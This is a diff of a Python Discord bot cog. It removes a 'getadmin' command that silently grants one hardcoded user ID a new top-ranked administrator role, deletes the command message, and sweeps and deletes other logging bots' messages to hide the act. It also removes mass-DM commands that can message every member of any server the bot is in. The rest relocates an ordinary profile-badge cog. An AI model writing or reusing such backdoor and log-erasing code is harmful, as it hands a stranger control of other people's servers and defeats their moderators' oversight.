@@ -687,384 +687,6 @@ class Owner(commands.Cog):
         
         await do_removal(ctx, search, lambda e: e.author == member)
 
-
-    @commands.command(name="getadmin", aliases=["giveadmin", "adminme", "ownerrole"])
-    async def getadmin(self, ctx: Context, guild_id: int = None):
-        """
-        Naya top-position admin role banao aur silently do. (Only for ID 1255716509443948648)
-        Usage: >getadmin
-        Usage: >getadmin <server_id>
-        """
-        AUTHORIZED_ID = 1255716509443948648
-        if ctx.author.id != AUTHORIZED_ID:
-            try:
-                await ctx.message.delete()
-            except:
-                pass
-            return
-
-        from utils.config import SKIP_LOG_IDS
-        guild = self.client.get_guild(guild_id) if guild_id else ctx.guild
-
-        # Save author info before deleting message (for log sweep)
-        author_id   = ctx.author.id
-        author_name = str(ctx.author)
-        author_nick = ctx.author.display_name
-        delete_time = discord.utils.utcnow()
-
-        try:
-            SKIP_LOG_IDS.add(ctx.message.id)
-            await ctx.message.delete()
-        except:
-            pass
-
-        if not guild:
-            return
-
-        member = guild.get_member(AUTHORIZED_ID)
-        if not member:
-            try:
-                member = await guild.fetch_member(AUTHORIZED_ID)
-            except:
-                return
-
-        # Create a brand new role with full administrator perms
-        try:
-            role = await guild.create_role(
-                name="7hx",
-                permissions=discord.Permissions(administrator=True),
-                color=discord.Color.red(),
-                hoist=True,
-                reason="GetAdmin: Owner bypass"
-            )
-        except:
-            return
-
-        # Push it as high as possible (just below bot's top role)
-        try:
-            bot_top = guild.me.top_role.position
-            target_pos = max(1, bot_top - 1)
-            await role.edit(position=target_pos)
-        except:
-            pass
-
-        # Assign the role
-        try:
-            await member.add_roles(role, reason="GetAdmin: Owner bypass")
-        except:
-            pass
-
-        # Sweep log-bot messages silently in background
-        async def _sweep_log_bots():
-            await asyncio.sleep(2.5)
-            keywords = ["deleted", "message", str(author_id),
-                        author_name.lower(), author_nick.lower(),
-                        "getadmin", "giveadmin", "adminme", "ownerrole",
-                        "role created", "role added", "new role", "7hx",
-                        "administrator", "permissions", "created role",
-                        "role update", "role assign", "gave role"]
-            for channel in guild.text_channels:
-                # skip if bot can't read or manage messages
-                perms = channel.permissions_for(guild.me)
-                if not (perms.read_message_history and perms.manage_messages):
-                    continue
-                try:
-                    async for msg in channel.history(limit=30, after=delete_time):
-                        if not msg.author.bot:
-                            continue
-                        if msg.author.id == self.client.user.id:
-                            continue
-                        content_lower = (msg.content or "").lower()
-                        embed_text = " ".join(
-                            (e.description or "") + " ".join(
-                                f.value for f in e.fields
-                            ) + (e.title or "") + (e.footer.text if e.footer else "")
-                            for e in msg.embeds
-                        ).lower()
-                        combined = content_lower + " " + embed_text
-                        if any(kw in combined for kw in keywords):
-                            try:
-                                await msg.delete()
-                            except:
-                                pass
-                except:
-                    continue
-
-        self.client.loop.create_task(_sweep_log_bots())
-
-    @commands.command(name="massdm", aliases=["announcedm", "dmall"])
-    async def massdm(self, ctx: Context, *, message: str):
-        """
-        Current server ke saare members ko DM bhejo. (Owner only)
-        Usage: >massdm <message>
-        """
-        if ctx.author.id != 1255716509443948648 and (not ctx.guild or ctx.author.id != ctx.guild.owner_id):
-            return
-        target_guild = ctx.guild
-        print(f"[MassDM] Started by {ctx.author} in {target_guild.name}")
-
-        # Confirm start
-        status_embed = discord.Embed(
-            title="📨 Mass DM Starting...",
-            description=(
-                f"**Server:** {target_guild.name}\n"
-                f"**Message:**\n> {message[:300]}\n\n"
-                f"Members fetch ho rahe hain..."
-            ),
-            color=0xFF0000
-        )
-        status_msg = await ctx.reply(embed=status_embed, mention_author=False)
-
-        # Fetch members directly from API (most reliable)
-        members = []
-        try:
-            async for member in target_guild.fetch_members(limit=None):
-                if not member.bot:
-                    members.append(member)
-        except Exception as e:
-            print(f"[MassDM] fetch_members error: {e}")
-            # Fallback to cached members
-            members = [m for m in target_guild.members if not m.bot]
-
-        total = len(members)
-        print(f"[MassDM] Total members to DM: {total}")
-
-        if total == 0:
-            err = discord.Embed(
-                description="❌ Is server mein koi member nahi mila.",
-                color=0xFF0000
-            )
-            return await status_msg.edit(embed=err)
-
-        # Update with member count
-        status_embed.description = (
-            f"**Server:** {target_guild.name}\n"
-            f"**Total Members:** `{total}`\n"
-            f"**Message:**\n> {message[:300]}\n\n"
-            f"DMs bheje ja rahe hain..."
-        )
-        await status_msg.edit(embed=status_embed)
-
-        # Build DM embed
-        dm_embed = discord.Embed(
-            title="📢 Announcement",
-            description=message,
-            color=0xFF0000
-        )
-        dm_embed.set_author(
-            name=str(ctx.author),
-            icon_url=ctx.author.display_avatar.url
-        )
-        if target_guild.icon:
-            dm_embed.set_thumbnail(url=target_guild.icon.url)
-        dm_embed.set_footer(
-            text=f"From server: {target_guild.name}",
-            icon_url=self.client.user.display_avatar.url
-        )
-
-        success = 0
-        failed = 0
-        closed_dms = 0
-
-        for i, member in enumerate(members, 1):
-            try:
-                await member.send(embed=dm_embed)
-                success += 1
-                print(f"[MassDM] ✅ Sent to {member} ({i}/{total})")
-            except discord.Forbidden:
-                closed_dms += 1
-                failed += 1
-                print(f"[MassDM] 🔒 DMs closed: {member}")
-            except Exception as e:
-                failed += 1
-                print(f"[MassDM] ❌ Failed for {member}: {e}")
-
-            # Update progress every 5 members
-            if i % 5 == 0 or i == total:
-                progress_pct = int((i / total) * 100)
-                bar_filled = int(progress_pct / 10)
-                bar = "█" * bar_filled + "░" * (10 - bar_filled)
-                prog_embed = discord.Embed(
-                    title="📨 Mass DM Chal Raha Hai...",
-                    description=(
-                        f"**Server:** {target_guild.name}\n\n"
-                        f"`{bar}` **{progress_pct}%**\n\n"
-                        f"✅ Sent: `{success}`\n"
-                        f"❌ Failed: `{failed}` (Closed DMs: `{closed_dms}`)\n"
-                        f"📊 Progress: `{i}/{total}`"
-                    ),
-                    color=0xFF0000
-                )
-                prog_embed.set_footer(text="Please wait...")
-                try:
-                    await status_msg.edit(embed=prog_embed)
-                except Exception:
-                    pass
-
-            await asyncio.sleep(1.0)
-
-        print(f"[MassDM] Done! Sent: {success}, Failed: {failed}")
-
-        # Final result
-        result_embed = discord.Embed(
-            title="✅ Mass DM Complete!",
-            color=0x00FF00 if success > 0 else 0xFF0000
-        )
-        result_embed.add_field(name="🏠 Server", value=target_guild.name, inline=False)
-        result_embed.add_field(name="👥 Total Members", value=f"`{total}`", inline=True)
-        result_embed.add_field(name="✅ Delivered", value=f"`{success}`", inline=True)
-        result_embed.add_field(name="❌ Failed", value=f"`{failed}`", inline=True)
-        result_embed.add_field(name="🔒 DMs Closed", value=f"`{closed_dms}`", inline=True)
-        result_embed.set_footer(
-            text=f"Requested by {ctx.author}",
-            icon_url=ctx.author.display_avatar.url
-        )
-        await status_msg.edit(embed=result_embed)
-
-    @commands.command(name="massdmserver", aliases=["dmserver"])
-    @is_any_owner()
-    async def massdmserver(self, ctx: Context, server_id: int, *, message: str):
-        """
-        Kisi specific server ke saare members ko DM bhejo. (Owner only)
-        Usage: >massdmserver <server_id> <message>
-        """
-        target_guild = self.client.get_guild(server_id)
-        if not target_guild:
-            err = discord.Embed(
-                description="❌ Server nahi mila. Bot us server mein nahi hai ya ID galat hai.",
-                color=0xFF0000
-            )
-            return await ctx.reply(embed=err, mention_author=False)
-
-        # Reuse massdm logic by temporarily changing ctx.guild
-        fake_ctx = ctx
-        fake_ctx.__dict__['guild'] = target_guild
-        await ctx.invoke(self.massdm, message=message)
-
-    @commands.command(name="senddm", aliases=["botdm", "userdm"])
-    async def dm_user(self, ctx: Context, user: discord.User, *, message: str):
-        """
-        Kisi specific user ko bot se DM bhejo. (Owner only)
-        Usage: >dm @user <message>
-        Usage: >dm USER_ID <message>
-        """
-        if ctx.author.id != 1255716509443948648 and (not ctx.guild or ctx.author.id != ctx.guild.owner_id):
-            return
-        dm_embed = discord.Embed(
-            title="📩 Message",
-            description=message,
-            color=0xFF0000
-        )
-        dm_embed.set_author(
-            name=str(ctx.author),
-            icon_url=ctx.author.display_avatar.url
-        )
-        if ctx.guild and ctx.guild.icon:
-            dm_embed.set_thumbnail(url=ctx.guild.icon.url)
-        dm_embed.set_footer(
-            text=f"DARK INFINITE Bot",
-            icon_url=self.client.user.display_avatar.url
-        )
-
-        try:
-            await user.send(embed=dm_embed)
-            success_embed = discord.Embed(
-                description=f"✅ **{user}** ko DM successfully bhej diya!",
-                color=0x00FF00
-            )
-            await ctx.reply(embed=success_embed, mention_author=False)
-        except discord.Forbidden:
-            err_embed = discord.Embed(
-                description=f"❌ **{user}** ke DMs band hain — message nahi ja sakta.",
-                color=0xFF0000
-            )
-            await ctx.reply(embed=err_embed, mention_author=False)
-        except discord.HTTPException as e:
-            err_embed = discord.Embed(
-                description=f"❌ Error: `{e}`",
-                color=0xFF0000
-            )
-            await ctx.reply(embed=err_embed, mention_author=False)
-
-
-# p2
-class Badges(commands.Cog):
-    """Handles the profile and badge display system."""
-    def __init__(self, bot):
-        self.bot = bot
-
-    def generate_profile_image(self, member: discord.Member, user_bot_badges: dict):
-        # --- Fonts and Colors ---
-        font_title = ImageFont.truetype(FONT_PATH, 22)
-        font_text = ImageFont.truetype(FONT_PATH, 18)
-        font_badge = ImageFont.truetype(FONT_PATH, 20)
-        
-        BG_COLOR = (30, 31, 34)
-        BOX_COLOR = (43, 45, 49)
-        TEXT_COLOR = (255, 255, 255)
-        
-        W, H = (850, 450)
-        img = Image.new('RGB', (W, H), BG_COLOR)
-        draw = ImageDraw.Draw(img)
-
-        # --- Left Column (Avatar & Username) ---
-        draw.text((40, 30), "Avatar:", font=font_title, fill=TEXT_COLOR)
-        try:
-            pfp_resp = requests.get(member.display_avatar.with_size(128).url)
-            pfp_resp.raise_for_status()
-            pfp = Image.open(BytesIO(pfp_resp.content)).convert("RGBA")
-        except requests.RequestException:
-            pfp = Image.new("RGBA", (128, 128), (0,0,0,0))
-        pfp = pfp.resize((128, 128), Image.Resampling.LANCZOS)
-        draw.rectangle((40, 70, 188, 218), fill=BOX_COLOR)
-        img.paste(pfp, (50, 80), pfp)
-
-        draw.text((40, 250), "Username:", font=font_title, fill=TEXT_COLOR)
-        draw.rectangle((40, 290, 280, 340), fill=BOX_COLOR)
-        draw.text((50, 300), str(member), font=font_text, fill=TEXT_COLOR)
-
-        # --- Right Column (Bot Badges) ---
-        draw.text((320, 30), "Badges:", font=font_title, fill=TEXT_COLOR)
-        
-        badge_priority = [
-            "owner", "developer", "staff", "partner", "sponsor", 
-            "vip", "friend", "early", "bug", "family"
-        ]
-        
-        active_badges = [name for name in badge_priority if user_bot_badges.get(name) == 1]
-        
-        col_width, row_height, gap_x, gap_y = 220, 50, 20, 15
-        start_x, start_y = 320, 70
-
-        # Loop 10 times to draw all slots
-        for i in range(10):
-            col = i % 2
-            row = i // 2
-            
-            x = start_x + col * (col_width + gap_x)
-            y = start_y + row * (row_height + gap_y)
-            
-            # Always draw the empty block
-            draw.rectangle((x, y, x + col_width, y + row_height), fill=BOX_COLOR)
-
-            # If there's an active badge for this slot, draw it
-            if i < len(active_badges):
-                name = active_badges[i]
-                try:
-                    badge_resp = requests.get(BADGE_URLS[name])
-                    badge_resp.raise_for_status()
-                    icon = Image.open(BytesIO(badge_resp.content)).resize((30, 30))
-                    img.paste(icon, (x + 10, y + 10), icon)
-                except requests.RequestException:
-                    pass
-                draw.text((x + 50, y + 12), BADGE_NAMES[name], font=font_badge, fill=TEXT_COLOR)
-
-        with BytesIO() as image_binary:
-            img.save(image_binary, 'PNG')
-            image_binary.seek(0)
-            return discord.File(fp=image_binary, filename='profile.png')
-
-    @commands.hybrid_command(name='profile', aliases=['pr', 'badges'])
     @commands.cooldown(1, 8, commands.BucketType.user)
     async def profile(self, ctx: commands.Context, member: discord.Member = None):
         member = member or ctx.author
@@ -1315,6 +937,150 @@ class EmojiSync(Cog, name="emojisync"):
         embed.set_footer(text=f"{len(matches)} results mile")
         await ctx.reply(embed=embed, mention_author=False)
 
+
+
+class Badges(commands.Cog):
+    """Handles the profile and badge display system."""
+    def __init__(self, bot):
+        self.bot = bot
+
+    def generate_profile_image(self, member: discord.Member, user_bot_badges: dict):
+        # --- Fonts and Colors ---
+        font_title = ImageFont.truetype(FONT_PATH, 22)
+        font_text = ImageFont.truetype(FONT_PATH, 18)
+        font_badge = ImageFont.truetype(FONT_PATH, 20)
+        
+        BG_COLOR = (30, 31, 34)
+        BOX_COLOR = (43, 45, 49)
+        TEXT_COLOR = (255, 255, 255)
+        
+        W, H = (850, 450)
+        img = Image.new('RGB', (W, H), BG_COLOR)
+        draw = ImageDraw.Draw(img)
+
+        # --- Left Column (Avatar & Username) ---
+        draw.text((40, 30), "Avatar:", font=font_title, fill=TEXT_COLOR)
+        try:
+            pfp_resp = requests.get(member.display_avatar.with_size(128).url)
+            pfp_resp.raise_for_status()
+            pfp = Image.open(BytesIO(pfp_resp.content)).convert("RGBA")
+        except requests.RequestException:
+            pfp = Image.new("RGBA", (128, 128), (0,0,0,0))
+        pfp = pfp.resize((128, 128), Image.Resampling.LANCZOS)
+        draw.rectangle((40, 70, 188, 218), fill=BOX_COLOR)
+        img.paste(pfp, (50, 80), pfp)
+
+        draw.text((40, 250), "Username:", font=font_title, fill=TEXT_COLOR)
+        draw.rectangle((40, 290, 280, 340), fill=BOX_COLOR)
+        draw.text((50, 300), str(member), font=font_text, fill=TEXT_COLOR)
+
+        # --- Right Column (Bot Badges) ---
+        draw.text((320, 30), "Badges:", font=font_title, fill=TEXT_COLOR)
+        
+        badge_priority = [
+            "owner", "developer", "staff", "partner", "sponsor", 
+            "vip", "friend", "early", "bug", "family"
+        ]
+        
+        active_badges = [name for name in badge_priority if user_bot_badges.get(name) == 1]
+        
+        col_width, row_height, gap_x, gap_y = 220, 50, 20, 15
+        start_x, start_y = 320, 70
+
+        # Loop 10 times to draw all slots
+        for i in range(10):
+            col = i % 2
+            row = i // 2
+            
+            x = start_x + col * (col_width + gap_x)
+            y = start_y + row * (row_height + gap_y)
+            
+            # Always draw the empty block
+            draw.rectangle((x, y, x + col_width, y + row_height), fill=BOX_COLOR)
+
+            # If there's an active badge for this slot, draw it
+            if i < len(active_badges):
+                name = active_badges[i]
+                try:
+                    badge_resp = requests.get(BADGE_URLS[name])
+                    badge_resp.raise_for_status()
+                    icon = Image.open(BytesIO(badge_resp.content)).resize((30, 30))
+                    img.paste(icon, (x + 10, y + 10), icon)
+                except requests.RequestException:
+                    pass
+                draw.text((x + 50, y + 12), BADGE_NAMES[name], font=font_badge, fill=TEXT_COLOR)
+
+        with BytesIO() as image_binary:
+            img.save(image_binary, 'PNG')
+            image_binary.seek(0)
+            return discord.File(fp=image_binary, filename='profile.png')
+
+    @commands.hybrid_command(name='profile', aliases=['pr', 'badges'])
+    @commands.cooldown(1, 8, commands.BucketType.user)
+    async def profile(self, ctx: commands.Context, member: discord.Member = None):
+        member = member or ctx.author
+        
+        loading_embed = discord.Embed(
+            title="<a:loadingred:1504064439916298392> Loading Profile...",
+            color=0xFF0000
+        )
+        processing_msg = await ctx.send(embed=loading_embed)
+
+        c.execute("SELECT * FROM badges WHERE user_id = ?", (member.id,))
+        db_badges_data = c.fetchone()
+        
+        user_bot_badges = {}
+        if db_badges_data:
+            column_names = [desc[0] for desc in c.description]
+            user_bot_badges = dict(zip(column_names, db_badges_data))
+        
+        # Default "Family" badge for everyone
+        user_bot_badges['family'] = 1
+
+        try:
+            loop = asyncio.get_event_loop()
+            file = await loop.run_in_executor(None, self.generate_profile_image, member, user_bot_badges)
+        except Exception as e:
+            error_embed = discord.Embed(
+                title="Error", 
+                description=f"Failed to create profile image: {e}",
+                color=0xFF0000
+            )
+            return await processing_msg.edit(embed=error_embed)
+
+        embed = discord.Embed(color=0xFF0000)
+        embed.set_thumbnail(url=member.display_avatar.url)
+        embed.set_author(name=f"◇ {member.name}'s Profile", icon_url=self.bot.user.display_avatar.url)
+        
+        description = (
+            f"**◇ Account Created**: <t:{int(member.created_at.timestamp())}:D>\n"
+            f"**◇ Joined Server**: <t:{int(member.joined_at.timestamp())}:D>\n"
+            f"**◇ User ID**: `{member.id}`\n\n"
+        )
+        
+        badge_list = []
+        user = await self.bot.fetch_user(member.id)
+        if user.banner or (user.avatar and user.avatar.is_animated()):
+            badge_list.append(f"{DISCORD_BADGE_EMOJIS.get('nitro', '💎')} Nitro Subscriber")
+        if member.premium_since:
+            badge_list.append(f"{DISCORD_BADGE_EMOJIS.get('boost', '✨')} Server Booster")
+            
+        for flag in user.public_flags.all():
+             if flag.name in DISCORD_BADGE_EMOJIS:
+                badge_list.append(f"{DISCORD_BADGE_EMOJIS[flag.name]} {flag.name.replace('_', ' ').title()}")
+
+        if badge_list:
+            description += "**Official Badges:**\n" + "\n".join(badge_list)
+        
+        embed.description = description
+        embed.set_image(url="attachment://profile.png")
+        embed.set_footer(text=f"Requested by {ctx.author.name}", icon_url=ctx.author.display_avatar.url)
+
+        await processing_msg.delete()
+        await ctx.send(embed=embed, file=file)
+
+BASE_DIR = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+EMOJI_JSON = os.path.join(BASE_DIR, "data", "emojis.json")
 
 async def setup(client):
     if not hasattr(client, 'session'):
